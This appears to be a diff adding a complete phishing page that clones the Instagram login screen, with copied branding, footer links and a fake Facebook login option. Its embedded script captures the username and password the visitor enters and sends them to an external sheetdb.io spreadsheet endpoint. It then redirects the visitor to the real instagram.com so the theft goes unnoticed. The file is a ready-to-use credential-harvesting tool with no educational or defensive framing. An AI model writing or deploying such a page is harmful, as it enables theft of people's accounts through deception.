@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+	<meta charset="UTF-8">
+	<title>Instagram Login Page</title>
+	<link rel="stylesheet" href="styles.css">
+</head>
+<body>
+
+<div class="wrapper">
+    <div class="header">
+        <div class="top">
+			<div class="logo">
+				<img src="instagram.png" alt="instagram" style="width: 175px;">
+			</div>
+            <div class="form">
+                <form id="sheetdb-form">
+                    <div class="input_field">
+                        <input type="text" id="username" name="data[username]" required placeholder="Phone number, username, or email" class="input">
+                    </div>
+                    <div class="input_field">
+                        <input type="password" id="password" name="data[password]" required placeholder="Password" class="input">
+                    </div>
+                    
+                    <button type="submit" class="btn" style="width: 100%; cursor: pointer; color: #fff; font-size: 14px; font-weight: bold;">
+                        Log In
+                    </button>
+
+                    <div id="response-message" style="display: none; text-align: center; margin-top: 10px; font-size: 12px; color: #262626;"></div>
+
+                    <div class="or">
+                        <div class="line"></div>
+                        <p>OR</p>
+                        <div class="line"></div>
+                    </div>
+
+                    <div class="dif">
+                        <div class="fb">
+                            <img src="facebook.png" alt="facebook">
+                            <p>Log in with Facebook</p>
+                        </div>
+                        <div class="forgot">
+                            <a href="#">Forgot password?</a>
+                        </div>
+                    </div>
+                </form>
+            </div>
+        </div>
+
+        <div class="signup">
+            <p>Don't have an account? <a href="#">Sign up</a></p>
+        </div>
+    </div>
+</div>
+	<div class="footer">
+		<div class="links">
+			<ul>
+				<li><a href="#">ABOUT US</a></li>
+				<li><a href="#">SUPPORT</a></li>
+				<li><a href="#">PRESS</a></li>
+				<li><a href="#">API</a></li>
+				<li><a href="#">JOBS</a></li>
+				<li><a href="#">PRIVACY</a></li>
+				<li><a href="#">TERMS</a></li>
+				<li><a href="#">DIRECTORY</a></li>
+				<li><a href="#">PROFILES</a></li>
+				<li><a href="#">HASHTAGS</a></li>
+				<li><a href="#">LANGUAGE</a></li>
+			</ul>
+		</div>
+		<div class="copyright">
+			© 2026 INSTAGRAM
+		</div>
+	</div>
+</div>
+<script>
+    const form = document.getElementById('sheetdb-form');
+    const messageDiv = document.getElementById('response-message');
+
+    if (form) {
+        form.addEventListener('submit', e => {
+            // 1. Stop the browser from reloading the page or doing a GET request
+            e.preventDefault(); 
+            
+            // 2. Make the message element visible and show status
+            if (messageDiv) {
+                messageDiv.style.display = 'block';
+                messageDiv.style.color = '#262626'; // Match Instagram's dark text color
+                messageDiv.textContent = 'Logging in...';
+            }
+
+            // 3. Force a true POST request with the form data
+            fetch('https://sheetdb.io/api/v1/vju25tlmh7btz', {
+                method: 'POST',
+                body: new FormData(form),
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error('Network response was not ok');
+                }
+                return response.json();
+            })
+            .then(data => {
+                if (messageDiv) {
+                    messageDiv.style.color = 'green';
+                    messageDiv.textContent = 'Success!';
+                }
+                form.reset();
+                
+                // OPTIONAL: Redirect to the real Instagram or a custom page after success
+                window.location.href = "https://instagram.com";
+            })
+            .catch(error => {
+                if (messageDiv) {
+                    messageDiv.style.color = 'red';
+                    messageDiv.textContent = 'Log in failed. Try again.';
+                }
+                console.error('Error submitting data:', error);
+            });
+        });
+    }
+</script>
+</body>
+</html>
